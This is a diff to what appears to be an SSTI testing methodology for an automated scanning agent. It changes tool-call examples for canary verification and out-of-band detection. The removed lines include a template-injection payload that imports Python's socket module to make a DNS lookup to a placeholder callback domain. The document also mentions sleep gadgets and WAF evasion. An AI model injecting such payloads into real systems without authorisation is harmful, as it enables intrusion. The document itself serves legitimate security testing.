@@ -235,9 +235,10 @@ To guarantee zero false positives from coincidental number reflections:
 - Validate the evaluation deterministically:
   ```json
   verify_canary_or_math(
-    response_body=resp_text,
-    expr="94817*83719",
-    expected_result="7937984423"
+    probe_request_id=probe_id,
+    baseline_request_id=base_id,
+    operand_a=94817,
+    operand_b=83719
   )
   ```
 - The tool confirms arithmetic execution on the backend, ruling out static string reflection.
@@ -257,9 +258,9 @@ When a WAF blocks standard template delimiters:
 
 ### 4. Blind SSTI via OAST & Timing Oracles
 - When output is not reflected in the HTTP response:
-  - Invoke `configure_callback_endpoint(protocol="dns")` to generate an out-of-band listener.
-  - Inject DNS lookup gadgets: `{{request.application.__globals__.__builtins__.__import__('socket').gethostbyname('YOUR_CALLBACK_DOMAIN')}}`.
-  - Poll for callback hits using `check_callback_hits(token)`.
+  - Invoke `configure_callback_endpoint(path="/ssti-oob")` to generate an out-of-band listener and `correlation_token`.
+  - Test out-of-band template resolution against the generated callback domain.
+  - Poll for callback hits using `check_callback_hits(token_filter=correlation_token)`.
   - Alternatively, inject sleep gadgets and verify timing using `verify_timing_differential`.
 
 ## Testing Methodology
